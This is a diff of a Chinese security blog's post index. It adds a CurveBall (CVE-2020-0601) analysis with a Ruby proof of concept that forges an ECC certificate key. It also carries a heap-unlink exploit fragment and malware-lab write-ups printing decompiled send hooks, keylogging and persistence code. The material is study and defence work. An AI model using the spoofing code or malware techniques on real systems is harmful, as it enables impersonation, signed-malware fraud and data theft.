+漏洞分析漏洞利用样例真实情形下系统使用ECC证书的例子：
+
+windows与wikipedia进行^TLS可靠通信，wikipedia拥有由CA中心颁发的证书：
+
+
+
+wikipedia将证书发送给windows：
+
+
+
+windows会将证书放到自己的缓存中以方便下次使用，当下次使用时证书存在缓存中，则使用缓存中的证书进行校验：
+
+
+
+攻击者可以伪造假的网站证书来伪装成合法网站通过windows证书校验：
+
+
+这里【4】就是利用了CVE-2020-0601漏洞，该漏洞实则为windows证书缓存机制的漏洞。
+缓存中保存了一些证书的公钥，攻击者可以使用其中一个的公钥进行伪造证书：
+
+而由于缓存的证书没有验证椭圆曲线的定义，导致了证书的伪造成功：
+
+这里就可以通过上述显式的指定ECC（指定p，a，b）来伪造可靠证书中的椭圆曲线，然后指定生成元等于公钥，这样私钥就是1，伪造出证书。
+POCOllypwn的POC：
+require &#x27;openssl&#x27;# 读取文件raw =   File.read ARGV[0]# 将合法证书读取为证书ca  =   OpenSSL::X509::Certficate.new(raw)# 获取合法证书公钥ca_pubkey   =   ca.public_key# 设置私钥为1ca_pubkey.private_key   =   1# 获取椭圆曲线的参数group   =   ca_pubkey.group# 设置生成元等于公钥group.set_generator(ca_pubkey.public_key,group.order,group.cofactor)# 保证使用的是ECC的参数group.asn1_flag =   OpenSSL::PKey::EC::EXPLICIT_CURVE# 在公钥（最终点）基础上设置修改后的椭圆参数ca_pubkey.group =   group# 写入伪造证书File.open(&quot;spoofed_ca.key&quot;,&#x27;w&#x27;)&#123;|f|f.write  ca_pubkey.to_pem&#125;
+
+code signing 欺骗为软件进行签名：
+
+攻击成功。
+安装好补丁的则提示证书不可信：
+
+参考：
+https://www.youtube.com/watch?v=8RI60aRyhoE
+
+
+https://github.com/ollypwn/CurveBall
+
+
+https://ctf-wiki.github.io/ctf-wiki/crypto/signature/elgamal-zh/
+
+
+https://blog.trendmicro.com/trendlabs-security-intelligence/an-in-depth-technical-analysis-of-curveball-cve-2020-0601/
+
+
+https://www.anquanke.com/post/id/201228#h2-5
+
+]]></content>
+      <categories>
+        <category>pwn</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>Windows</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Fuzzing random programs without execve() 译文</title>
     <url>/2023/10/16/Fuzzing%20random%20programs%20without%20execve%E8%AF%91%E6%96%87/</url>
     <content><![CDATA[Fuzzing random programs without execve()原作者：lcamtuf
@@ -10930,6 +10930,237 @@ cur_location = &lt;COMPILE_TIME_RANDOM&gt;;//当前位置信息，一个随机�
 
 即在每个插桩的地方，afl-as设置一个随机数标识当前分支信息，然后将前一个随机数和当前随机数抑或后存放到共享内存中，计数器加1累加分支语句执行的次数。
 参考文章：http://rk700.github.io/2017/12/28/afl-internals/
+]]></content>
+      <categories>
+        <category>AFL笔记</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+        <tag>fuzz</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>afl-fuzz.c main函数简单流程</title>
+    <url>/2023/10/16/afl-fuzz_main/</url>
+    <content><![CDATA[afl-fuzz.c main函数简单流程（关键步骤省略）预处理
+打印afl程序信息；
+
+SAYF(cCYA &quot;afl-fuzz &quot; cBRI VERSION cRST &quot; by &lt;lcamtuf@google.com&gt;\n&quot;);
+
+
+
+
+检查文件是否存在；
+
+doc_path = access(DOC_PATH, F_OK) ? &quot;docs&quot; : DOC_PATH;   
+
+
+设置一个种子，方便后续随机量的设置；
+
+gettimeofday(&amp;tv, &amp;tz);srandom(tv.tv_sec ^ tv.tv_usec ^ getpid());
+
+
+根据命令行初始化并检查一些参数；
+
+i：输入语料文件夹，对应变量in_dir；
+o：fuzz输出文件夹，对应变量out_dir；
+M，S：多线程模式下的Master和Server，Master会采取强制确定性变异，然后进行随进行变异，而Server会采取dumb mode进行fuzz，即不进行确定性变异；
+f：用来进行fuzz的文件，对应变量out_file；
+x：确定性变异阶段的字典(?)，对应变量extras_dir；
+t：目标程序运行case的限制时间，对应变量timeout_given；
+m：目标程序运行内存的限制，对应变量mem_limit；
+d：跳过确定性变异，对应变量skip_deterministic；
+B：指定fuzz_bitmap来跳过该case；
+C：crash mode；
+n：dumb mode(随机模式，且不进行插桩)；
+T：text banner；
+Q；QEMU mode；
+
+
+设置信号句柄sa：
+
+
+setup_signal_handlers();
+
+
+检查ASAN设置：
+
+check_asan_opts();
+
+
+修正fuzzer ID：
+
+if (sync_id) fix_up_sync();
+
+
+检查输入输出文件夹：
+
+if (!strcmp(in_dir, out_dir))    FATAL(&quot;Input and output directories can&#x27;t be the same&quot;);
+
+
+若设置了dumb mode则检查与其冲突的模式：
+
+if (dumb_mode) &#123;    if (crash_mode) FATAL(&quot;-C and -n are mutually exclusive&quot;);    if (qemu_mode)  FATAL(&quot;-Q and -n are mutually exclusive&quot;);&#125;
+
+
+一些环境变量的设置以及检查。
+
+保存命令行：
+
+
+save_cmdline(argc, argv);
+
+
+调整banner的展示效果(将fuzzer id写上)：
+
+fix_up_banner(argv[optind]);
+
+
+检查是否在TTY终端：
+
+check_if_tty();
+
+
+查询/proc/stat得知内核信息并打印：
+
+get_core_count();
+
+
+构建绑定到特定核心的进程列表：
+
+#ifdef HAVE_AFFINITY    bind_to_free_cpu();#endif /* HAVE_AFFINITY */
+
+
+检查crash的转存以及CPU的管理者(主要通过检查/sys/devices/system/cpu/cpu0/cpufreq/scaling_governor这类的设备文件)：
+
+check_crash_handling(); check_cpu_governor();
+
+
+检查环境变量AFL_POST_LIBRARY，该环境变量用于对变异后的testcases格式进行修正，如计算校验和等：
+
+setup_post();
+
+使用后会进行如下编译：
+gcc -shared -Wall -O3 post_library.so.c -o post_library.so
+
+
+设置共享内存块以及virgin_bits(用来记录总分支路径信息:Regions yet untouched by fuzzing)：
+
+setup_shm();
+
+
+扩展路径记录的表：
+
+init_count_class16();
+
+喂数据
+设置输出文件夹和文件描述符：
+
+setup_dirs_fds();
+
+
+读取测试用例进入队列中，包括对输入文件夹权限、内容等的检查：
+
+read_testcases();
+
+
+自动载入token，即检查输入文件夹中是否有token文件夹，有则载入。这里查阅资料后：
+使用token是用来执行bitflip时降低消耗资源的一种策略，即将一个token代表一系列变异后覆盖路径未变化的语料。
+
+
+
+load_auto();
+
+
+在输出文件中为输入文件(变异后的)创建硬链接，以”id:”开头：#  define CASE_PREFIX &quot;id:&quot;，并根据其进行适当的调整：
+
+pivot_inputs();
+
+
+若存在token文件夹则载入该文件夹：
+
+if (extras_dir) load_extras(extras_dir);
+
+
+若没有设置”-t”的参数，则找到一个合理的”timeout”值，以防止不断地收缩这个”timeout”值：
+
+if (!timeout_given) find_timeout();
+
+
+若未设置输出文件夹，则为输出数据设置输出文件夹：
+
+if (!out_file) setup_stdio_file();
+
+
+检查目标程序的存在，且不是一个shell脚本，通过检查ELF头来判断是否为一个ELF文件，可以通过设置”AFL_SKIP_BIN_CHECK”环境变量来跳过该项检查：
+
+check_binary(argv[optind]);
+
+
+获取当前时间为开始时间：
+
+start_time = get_cur_time();
+
+
+判断是否为qemu模式的fuzz：
+
+if (qemu_mode)    use_argv = get_qemu_argv(argv[0], argv + optind, argc - optind);else    use_argv = argv + optind;
+
+执行fuzz（具体步骤后续详细分析）
+dry run，将种子文件直接作为输入文件喂给目标程序：
+
+perform_dry_run(use_argv);
+
+
+从队列中找到最合适的testcase，赋值给top_rated[]，并且设置q-&gt;favored：
+
+cull_queue();
+
+
+处理完初始语料后显示提示信息：
+
+show_init_stats();
+
+
+找到队列开始的位置：
+
+seek_to = find_start_position();
+
+
+更新统计信息文件：
+
+write_stats_file(0, 0, 0);
+
+
+自动保存token：
+
+save_auto();
+
+
+contrl+C，结束fuzz：
+
+if (stop_soon) goto stop_fuzzing;
+
+
+不在TTy终端也结束fuzz：
+
+  if (!not_on_tty) &#123;      sleep(4);      start_time += 4000;      if (stop_soon) goto stop_fuzzing;&#125;
+
+
+fuzz_one循环：
+
+while(1)&#123;    ......&#125;
+
+
+收尾工作，包括关闭文件描述符，销毁队列、token文件夹等：
+
+fclose(plot_file);destroy_queue();destroy_extras();ck_free(target_path);ck_free(sync_id);alloc_report();OKF(&quot;We&#x27;re done here. Have a nice day!\n&quot;);exit(0);
+
+
+参考链接：
+https://www.jianshu.com/p/487f5e451325
+https://blog.csdn.net/wxh0000mm/article/details/108828040
+https://bbs.pediy.com/thread-218671.htm
 ]]></content>
       <categories>
         <category>AFL笔记</category>
@@ -11921,7 +12152,7 @@ unlink()是用来把chunk移出bin用的，从double linked list移除
 如果有overflow可以覆盖到某个chunk q的pre size,free q时可以控制unlink(p)的p
 使得o的内容也可控
 利用unlink机制造成dword shoot：
-FD&#x3D;p-&gt;fd&#x3D;&#x66;&#114;&#101;&#x65;&#64;&#103;&#x6f;&#116;&#x2e;&#112;&#x6c;&#x74;&#45;&#48;&#x78;&#x31;&#56;
+FD&#x3D;p-&gt;fd&#x3D;&#102;&#114;&#101;&#x65;&#x40;&#x67;&#x6f;&#x74;&#x2e;&#112;&#108;&#116;&#45;&#48;&#x78;&#x31;&#56;
 BK&#x3D;p-&gt;bk&#x3D;shellcode
 
 
@@ -11974,237 +12205,6 @@ from pwn import *#context.log_level=&quot;debug&quot;context.arch=&quot;amd64&qu
         <tag>漏洞分析</tag>
         <tag>pwn</tag>
         <tag>Linux</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>afl-fuzz.c main函数简单流程</title>
-    <url>/2023/10/16/afl-fuzz_main/</url>
-    <content><![CDATA[afl-fuzz.c main函数简单流程（关键步骤省略）预处理
-打印afl程序信息；
-
-SAYF(cCYA &quot;afl-fuzz &quot; cBRI VERSION cRST &quot; by &lt;lcamtuf@google.com&gt;\n&quot;);
-
-
-
-
-检查文件是否存在；
-
-doc_path = access(DOC_PATH, F_OK) ? &quot;docs&quot; : DOC_PATH;   
-
-
-设置一个种子，方便后续随机量的设置；
-
-gettimeofday(&amp;tv, &amp;tz);srandom(tv.tv_sec ^ tv.tv_usec ^ getpid());
-
-
-根据命令行初始化并检查一些参数；
-
-i：输入语料文件夹，对应变量in_dir；
-o：fuzz输出文件夹，对应变量out_dir；
-M，S：多线程模式下的Master和Server，Master会采取强制确定性变异，然后进行随进行变异，而Server会采取dumb mode进行fuzz，即不进行确定性变异；
-f：用来进行fuzz的文件，对应变量out_file；
-x：确定性变异阶段的字典(?)，对应变量extras_dir；
-t：目标程序运行case的限制时间，对应变量timeout_given；
-m：目标程序运行内存的限制，对应变量mem_limit；
-d：跳过确定性变异，对应变量skip_deterministic；
-B：指定fuzz_bitmap来跳过该case；
-C：crash mode；
-n：dumb mode(随机模式，且不进行插桩)；
-T：text banner；
-Q；QEMU mode；
-
-
-设置信号句柄sa：
-
-
-setup_signal_handlers();
-
-
-检查ASAN设置：
-
-check_asan_opts();
-
-
-修正fuzzer ID：
-
-if (sync_id) fix_up_sync();
-
-
-检查输入输出文件夹：
-
-if (!strcmp(in_dir, out_dir))    FATAL(&quot;Input and output directories can&#x27;t be the same&quot;);
-
-
-若设置了dumb mode则检查与其冲突的模式：
-
-if (dumb_mode) &#123;    if (crash_mode) FATAL(&quot;-C and -n are mutually exclusive&quot;);    if (qemu_mode)  FATAL(&quot;-Q and -n are mutually exclusive&quot;);&#125;
-
-
-一些环境变量的设置以及检查。
-
-保存命令行：
-
-
-save_cmdline(argc, argv);
-
-
-调整banner的展示效果(将fuzzer id写上)：
-
-fix_up_banner(argv[optind]);
-
-
-检查是否在TTY终端：
-
-check_if_tty();
-
-
-查询/proc/stat得知内核信息并打印：
-
-get_core_count();
-
-
-构建绑定到特定核心的进程列表：
-
-#ifdef HAVE_AFFINITY    bind_to_free_cpu();#endif /* HAVE_AFFINITY */
-
-
-检查crash的转存以及CPU的管理者(主要通过检查/sys/devices/system/cpu/cpu0/cpufreq/scaling_governor这类的设备文件)：
-
-check_crash_handling(); check_cpu_governor();
-
-
-检查环境变量AFL_POST_LIBRARY，该环境变量用于对变异后的testcases格式进行修正，如计算校验和等：
-
-setup_post();
-
-使用后会进行如下编译：
-gcc -shared -Wall -O3 post_library.so.c -o post_library.so
-
-
-设置共享内存块以及virgin_bits(用来记录总分支路径信息:Regions yet untouched by fuzzing)：
-
-setup_shm();
-
-
-扩展路径记录的表：
-
-init_count_class16();
-
-喂数据
-设置输出文件夹和文件描述符：
-
-setup_dirs_fds();
-
-
-读取测试用例进入队列中，包括对输入文件夹权限、内容等的检查：
-
-read_testcases();
-
-
-自动载入token，即检查输入文件夹中是否有token文件夹，有则载入。这里查阅资料后：
-使用token是用来执行bitflip时降低消耗资源的一种策略，即将一个token代表一系列变异后覆盖路径未变化的语料。
-
-
-
-load_auto();
-
-
-在输出文件中为输入文件(变异后的)创建硬链接，以”id:”开头：#  define CASE_PREFIX &quot;id:&quot;，并根据其进行适当的调整：
-
-pivot_inputs();
-
-
-若存在token文件夹则载入该文件夹：
-
-if (extras_dir) load_extras(extras_dir);
-
-
-若没有设置”-t”的参数，则找到一个合理的”timeout”值，以防止不断地收缩这个”timeout”值：
-
-if (!timeout_given) find_timeout();
-
-
-若未设置输出文件夹，则为输出数据设置输出文件夹：
-
-if (!out_file) setup_stdio_file();
-
-
-检查目标程序的存在，且不是一个shell脚本，通过检查ELF头来判断是否为一个ELF文件，可以通过设置”AFL_SKIP_BIN_CHECK”环境变量来跳过该项检查：
-
-check_binary(argv[optind]);
-
-
-获取当前时间为开始时间：
-
-start_time = get_cur_time();
-
-
-判断是否为qemu模式的fuzz：
-
-if (qemu_mode)    use_argv = get_qemu_argv(argv[0], argv + optind, argc - optind);else    use_argv = argv + optind;
-
-执行fuzz（具体步骤后续详细分析）
-dry run，将种子文件直接作为输入文件喂给目标程序：
-
-perform_dry_run(use_argv);
-
-
-从队列中找到最合适的testcase，赋值给top_rated[]，并且设置q-&gt;favored：
-
-cull_queue();
-
-
-处理完初始语料后显示提示信息：
-
-show_init_stats();
-
-
-找到队列开始的位置：
-
-seek_to = find_start_position();
-
-
-更新统计信息文件：
-
-write_stats_file(0, 0, 0);
-
-
-自动保存token：
-
-save_auto();
-
-
-contrl+C，结束fuzz：
-
-if (stop_soon) goto stop_fuzzing;
-
-
-不在TTy终端也结束fuzz：
-
-  if (!not_on_tty) &#123;      sleep(4);      start_time += 4000;      if (stop_soon) goto stop_fuzzing;&#125;
-
-
-fuzz_one循环：
-
-while(1)&#123;    ......&#125;
-
-
-收尾工作，包括关闭文件描述符，销毁队列、token文件夹等：
-
-fclose(plot_file);destroy_queue();destroy_extras();ck_free(target_path);ck_free(sync_id);alloc_report();OKF(&quot;We&#x27;re done here. Have a nice day!\n&quot;);exit(0);
-
-
-参考链接：
-https://www.jianshu.com/p/487f5e451325
-https://blog.csdn.net/wxh0000mm/article/details/108828040
-https://bbs.pediy.com/thread-218671.htm
-]]></content>
-      <categories>
-        <category>AFL笔记</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-        <tag>fuzz</tag>
       </tags>
   </entry>
   <entry>
@@ -12499,7 +12499,7 @@ char *__cdecl sub_100010B3(char *a1)&#123;  char *v2; // [esp+0h] [ebp-4h]  v2 =
 sub_10001097将读取的内容进行数学运算：
 int __cdecl sub_10001097(char a1, unsigned __int8 a2)&#123;  return a1 ^ (666 * a2 &gt;&gt; 4);&#125;
 
-将Lab11-02.ini中的内容按照上述逻辑解密得出”&#98;&#105;&#x6c;&#108;&#x79;&#64;&#x6d;&#97;&#108;&#119;&#x61;&#x72;&#x65;&#97;&#x6e;&#x61;&#108;&#x79;&#115;&#x69;&#x73;&#x62;&#x6f;&#111;&#x6b;&#46;&#99;&#x6f;&#x6d;“： 
+将Lab11-02.ini中的内容按照上述逻辑解密得出”&#98;&#x69;&#x6c;&#108;&#x79;&#x40;&#x6d;&#x61;&#x6c;&#x77;&#97;&#114;&#x65;&#x61;&#110;&#97;&#x6c;&#121;&#x73;&#105;&#x73;&#98;&#x6f;&#x6f;&#107;&#46;&#x63;&#x6f;&#x6d;“： 
 #include&lt;iostream&gt;#include&lt;cstring&gt;using namespace std;char test(char a1,int a2) &#123;	return a1 ^ (666 * a2 &gt;&gt; 4);&#125;int main() &#123;	char *ptr = &quot;CHMMXaL@MV@SD@O@MXRHRCNNJBNL&quot;;	for (int i = 0; i &lt; strlen(ptr); ++i) &#123;		cout &lt;&lt; test(ptr[i], 0x32);	&#125;	cout &lt;&lt; endl;&#125;
 
 
@@ -12541,7 +12541,7 @@ sub_1000113D函数是跳板首先要去的函数。
 sub_1000113D函数首先判断send的字符串中是否有”RCPT TO:”的字符串，即调用send的方法是否为一个SMTP协议的方法：
 if ( strstr(Str, SubStr) )                    // RCPT TO:  &#123;    v4 = strlen(::Str);    memcpy(Dst, aRcptTo_1, v4);    v5 = strlen(aRcptTo_2);    memcpy(&amp;Dst[v5], email_address_100034A0, 0x101u);    strcat(Dst, Source);    v6 = strlen(Dst);    trampoline_10003484(a1, Dst, v6, a4);  &#125;
 
-然后会向先前解密得到的地址”&#x62;&#105;&#x6c;&#x6c;&#x79;&#64;&#109;&#x61;&#x6c;&#x77;&#97;&#x72;&#101;&#x61;&#110;&#97;&#108;&#x79;&#115;&#105;&#115;&#98;&#111;&#x6f;&#107;&#46;&#x63;&#x6f;&#109;“发送send发送的邮件。
+然后会向先前解密得到的地址”&#98;&#x69;&#x6c;&#108;&#x79;&#64;&#109;&#x61;&#108;&#x77;&#97;&#114;&#x65;&#97;&#110;&#x61;&#108;&#x79;&#115;&#105;&#x73;&#x62;&#x6f;&#111;&#107;&#x2e;&#99;&#111;&#109;“发送send发送的邮件。
 然后调用跳板指令调用正确的send函数：
 return trampoline_10003484(a1, Str, a3, a4);
 
@@ -12550,9 +12550,9 @@ return trampoline_10003484(a1, Str, a3, a4);
 为了使这个恶意代码正确安装，Lab11-02.ini必须放置在何处？放在系统目录C:\WINDOWS\system32\。
 这个安装的恶意代码如何驻留？注册表中的AppInit_Dlls值使得系统调用User32.dll时会加载spoolvxx32.dll来保持驻留。
 这个恶意代码采用的用户态Rootkit技术是什么？使用hook技术在系统调用 wsock32.dll中的send函数之前插入一段指令。
-挂钩代码做了什么？会检查出系统向外发出的带有”RCPT TO:”的数据包，将数据包发送给”&#x62;&#x69;&#x6c;&#x6c;&#121;&#64;&#109;&#x61;&#108;&#119;&#x61;&#x72;&#101;&#x61;&#110;&#x61;&#x6c;&#121;&#x73;&#105;&#115;&#98;&#111;&#111;&#x6b;&#x2e;&#x63;&#x6f;&#x6d;“。
+挂钩代码做了什么？会检查出系统向外发出的带有”RCPT TO:”的数据包，将数据包发送给”&#98;&#105;&#108;&#x6c;&#x79;&#x40;&#x6d;&#97;&#108;&#119;&#97;&#x72;&#101;&#x61;&#x6e;&#97;&#x6c;&#121;&#x73;&#x69;&#x73;&#x62;&#111;&#x6f;&#107;&#x2e;&#99;&#x6f;&#109;“。
 哪个或者哪些进程执行了这个恶意攻击，为什么？针对了MSIMN.exe，THEBAT.exe，OUTLOOK.exe，因为它们都是电子邮箱客户端程序。
-ini文件的意义是什么？包含了一个加密的恶意电子邮箱地址：”&#x62;&#x69;&#108;&#108;&#x79;&#64;&#109;&#97;&#x6c;&#x77;&#97;&#114;&#x65;&#x61;&#110;&#97;&#x6c;&#121;&#x73;&#x69;&#x73;&#98;&#111;&#111;&#107;&#46;&#x63;&#111;&#109;“。
+ini文件的意义是什么？包含了一个加密的恶意电子邮箱地址：”&#x62;&#x69;&#x6c;&#x6c;&#x79;&#x40;&#109;&#97;&#x6c;&#x77;&#x61;&#114;&#x65;&#x61;&#110;&#x61;&#x6c;&#121;&#115;&#x69;&#x73;&#x62;&#111;&#111;&#107;&#x2e;&#x63;&#x6f;&#x6d;“。
 你怎样用WireShark动态抓获这个恶意代码的行为？监听网卡后过滤出SMTP协议相关的包即可。
 Lab11-03简要分析Lab11-03.exe的main函数结果如下：
 int __cdecl main(int argc, const char **argv, const char **envp)&#123;  CHAR FileName; // [esp+0h] [ebp-104h]  CopyFileA(ExistingFileName, NewFileName, 0);  sprintf(&amp;FileName, aCWindowsSystem_0, aCisvcExe);  write_shellcode_401070(&amp;FileName);  system(aNetStartCisvc);  return 0;&#125;
@@ -12627,120 +12627,6 @@ Q3：Lab11-03.exe如何安装Lab11-03.dll使其长期驻留？将Lab11-03.dll复
 Q4：这个恶意代码感染Windows系统的哪个文件？感染了C:\WINDOWS\System32\cisvc.exe。
 Q5：Lab11-03.dll做了什么？记录键盘和窗口输入，并保存在C:\WINDOWS\System32\kernel64x.dll中。
 Q6：这个恶意代码将收集的数据存放在何处？保存在C:\WINDOWS\System32\kernel64x.dll中。
-]]></content>
-      <categories>
-        <category>恶意代码分析实战</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>恶意代码分析实战 Lab6</title>
-    <url>/2023/10/16/lab6/</url>
-    <content><![CDATA[Lab6-1Q1：在main函数调用的唯一子过程中发现的主要代码结构是什么？主要是对0x401000处的函数返回值进行一个if判断。
-.text:00401040                 push    ebp.text:00401041                 mov     ebp, esp.text:00401043                 push    ecx.text:00401044                 call    sub_401000.text:00401049                 mov     [ebp+var_4], eax.text:0040104C                 cmp     [ebp+var_4], 0.text:00401050                 jnz     short loc_401056.text:00401052                 xor     eax, eax.text:00401054                 jmp     short loc_40105B.text:00401056 loc_401056:                             ; CODE XREF: _main+10↑j.text:00401056                 mov     eax, 1.text:0040105B.text:0040105B loc_40105B:                             ; CODE XREF: _main+14↑j.text:0040105B                 mov     esp, ebp.text:0040105D                 pop     ebp.text:0040105E                 retn.text:0040105E _main           endp.text:0040105E
-
-[ebp+var_4]存储的是0x401000函数的返回值，eax存储main函数得返回值，这里判断0x401000函数的返回值是否为0，是0则main的函数返回0，不是则返回1。
-Q2：位于0x40105F的子过程是什么？0x40105F是printf函数。
-该函数调用方式：sub_40105F(aSuccessInterne, v1);
-aSuccessInterne是一段提示字符串：“Success: Internet Connection”，v1是判断网络是否连接的标识位。
-0x40105F是0x401000中调用的子函数，其伪代码如下：
-int __cdecl sub_40105F(int a1, int a2)&#123;  int v2; // edi  int v3; // ebx  v2 = _stbuf(&amp;stru_407098);  v3 = sub_401282(&amp;stru_407098, a1, &amp;a2);  _ftbuf(v2, &amp;stru_407098);  return v3;&#125;
-
-_stbuf用于初始化一片缓冲区，_ftbuf与之类似，是用于线程安全的处理，sub_401282实则为_output函数，用于可变参数列表的处理，这里的分析可以通过stru_407098的内容推测：
-.data:00407098 ; FILE stru_407098.data:00407098 stru_407098     FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;
-
-FILE实则为_IO_FILE的结构，FILE &lt;0, 0, 0, 2, 1, 0, 0, 0&gt;指向的是stdout标准输入流，所以可以推测出sub_40105F为printf函数。
-Q3：这个程序的目的是什么？检测系统能否连接网络，是则打印”Success: Internet Connection”，不是则打印”Error 1.1: No Internet”。
-Lab6-2Q1：main函数调用的第一个子过程执行了什么操作？与lab6-1中0x401000函数一样，判断系统是否连接网络，是则返回1，不能则返回0，并打印出网络状态的信息。
-.text:00401000                 push    ebp.text:00401001                 mov     ebp, esp.text:00401003                 push    ecx.text:00401004                 push    0               ; dwReserved.text:00401006                 push    0               ; lpdwFlags.text:00401008                 call    ds:InternetGetConnectedState.text:0040100E                 mov     [ebp+var_4], eax.text:00401011                 cmp     [ebp+var_4], 0.text:00401015                 jz      short loc_40102B.text:00401017                 push    offset aSuccessInterne ; &quot;Success: Internet Connection\n&quot;.text:0040101C                 call    printf.text:00401021                 add     esp, 4.text:00401024                 mov     eax, 1.text:00401029                 jmp     short loc_40103A.text:0040102B ; ---------------------------------------------------------------------------.text:0040102B.text:0040102B loc_40102B:                             ; CODE XREF: chk_con_401000+15↑j.text:0040102B                 push    offset aError11NoInter ; &quot;Error 1.1: No Internet\n&quot;.text:00401030                 call    printf.text:00401035                 add     esp, 4.text:00401038                 xor     eax, eax.text:0040103A.text:0040103A loc_40103A:                             ; CODE XREF: chk_con_401000+29↑j.text:0040103A                 mov     esp, ebp.text:0040103C                 pop     ebp.text:0040103D                 retn.text:0040103D chk_con_401000  endp
-
-Q2：位于0x40117F的子过程是什么？与Lab6-1中2的函数一样，为printf函数。
-Q3：被main函数调用的第二个子过程做了什么？首先call InternetOpenA(szAgent,0,0,0,0)：
-.text:00401049                 push    0               ; dwFlags.text:0040104B                 push    0               ; lpszProxyBypass.text:0040104D                 push    0               ; lpszProxy.text:0040104F                 push    0               ; dwAccessType.text:00401051                 push    offset szAgent  ; &quot;Internet Explorer 7.5/pma&quot;.text:00401056                 call    ds:InternetOpenA
-
-返回值传给[ebp+hInternet]：
-.text:0040105C                 mov     [ebp+hInternet], eax
-
-呼叫InternetOpenUrlA(hInternet,szUrl,0,0,0,0)，hInternet&#x3D;[ebp+hInternet]：
-.text:0040105C                 mov     [ebp+hInternet], eax.text:0040105F                 push    0               ; dwContext.text:00401061                 push    0               ; dwFlags.text:00401063                 push    0               ; dwHeadersLength.text:00401065                 push    0               ; lpszHeaders.text:00401067                 push    offset szUrl    ; &quot;http://www.practicalmalwareanalysis.com&quot;....text:0040106C                 mov     eax, [ebp+hInternet].text:0040106F                 push    eax             ; hInternet.text:00401070                 call    ds:InternetOpenUrlA
-
-判断InternetOpenUrlA返回值是否为0：
-.text:004010B7                 mov     [ebp+var_4], eax.text:004010BA                 cmp     [ebp+var_4], 0.text:004010BE                 jnz     short loc_4010E5
-
-这个if判断语句使用伪代码看比较方便：
-if ( hFile )  &#123;    v9 = InternetReadFile(hFile, &amp;Buffer, 0x200u, &amp;dwNumberOfBytesRead);    if ( v9 )    &#123;      if ( Buffer != 60 || v2 != 33 || v3 != 45 || v4 != 45 )// &lt;!--      &#123;        printf_40117F(aError23FailToG);        result = 0;      &#125;      else      &#123;        result = v5;      &#125;    &#125;    else    &#123;      printf_40117F(aError22FailToR);      InternetCloseHandle(hInternet);      InternetCloseHandle(hFile);      result = 0;    &#125;  &#125;  else  &#123;    printf_40117F(aError21FailToO);    InternetCloseHandle(hInternet);    result = 0;  &#125;  return result;
-
-若能打开 “http://www.practicalmalwareanalysis.com/cc.htm“ 这个网页，将返回的html数据包中的0x200长度的数据存在Buffer中，并将Buffer的内容与60,33,45,45这几个ascii的值进行比较，翻译为字符串即是”&lt;””!””-“”-“，为html语句的注释符号，没有注释符就打印错误信息，有则将ebp+var_20C处的局部变量作为返回值返回给上级调用。
-Q4：在这个子过程中使用了什么类型的代码结构？该函数调用了InternetReadFile函数，将打开的网站的返回包中的数据存到Buffer中，将Buffer中的注释部分解析出来。
-Q5：在这个程序中有任何基于网络的特征的指示吗？前文函数使用的参数的字符串：
-.data:004070C4 szUrl           db &#x27;http://www.practicalmalwareanalysis.com/cc.htm&#x27;,0..................data:004070F4 szAgent         db &#x27;Internet Explorer 7.5/pma&#x27;,0
-
-访问一个网址 http://www.practicalmalwareanalysis.com ，并使用Internet Explorer 7.5&#x2F;pma 作为http包中的 User-Agent。
-这个恶意代码的目的是什么？整体框架如下：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_40117F(aSuccessParsedC, v4);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-首先判断是否可以连接网络，可以则访问 http://www.practicalmalwareanalysis.com 这个网站，并将返回包中的注释解析，输出为“Success: Parsed command is %c”的形式，最后休眠60000ms然后关闭程序。
-Lab6-3Q1：比较在main函数于实验6-2的mian函数的调用。从main中调用的新的函数是什么？位于0x401130的函数是新出现的：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  char v4; // [esp+0h] [ebp-8h]  if ( !chk_if_con_401000() )    return 0;  v4 = get_html_401040();  if ( v4 )  &#123;    printf_401271(aSuccessParsedC, v4);    sub_401130(v4, *argv);    Sleep(0xEA60u);  &#125;  return 0;&#125;
-
-Q2：这个新的函数使用的参数是什么？sub_401130(v4, *argv);
-
-一个是v4，为html注释中解析出的字符，一个为argv[0]，是运行程序时传入的第一个参数，即程序的名字。
-Q3：这个函数包含的主要代码结构是什么？主要结构是一个HKEY局部变量以及一个switch语句。
-void __cdecl sub_401130(char a1, LPCSTR lpExistingFileName)&#123;  HKEY phkResult; // [esp+4h] [ebp-4h]  switch ( a1 )  &#123;    case 97:      CreateDirectoryA(PathName, 0);      break;    case 98:      CopyFileA(lpExistingFileName, (LPCSTR)Data, 1);      break;    case 99:      DeleteFileA((LPCSTR)Data);      break;    case 100:      RegOpenKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0xF003Fu, &amp;phkResult);      if ( RegSetValueExA(phkResult, ValueName, 0, 1u, Data, 0xFu) )        printf_401271(aError31CouldNo);      break;    case 101:      Sleep(0x186A0u);      break;    default:      printf_401271(aError32NotAVal);      break;  &#125;&#125;
-
-Q4：这个函数能够做什么？
-在路径 C:\Temp中创建一个文件；
-将运行程序时带的第二个参数为名的文件复制为 C:\Temp\cc.exe；
-删除 C:\Temp\cc.exe；
-将HKEY_LOCAL_MACHINE\Software\Microsoft\Windows\CurrentVersion\Run中设置C:\Temp\cc.exe；
-休眠100000ms；
-打印一段讯息；
-
-简单整理如下：
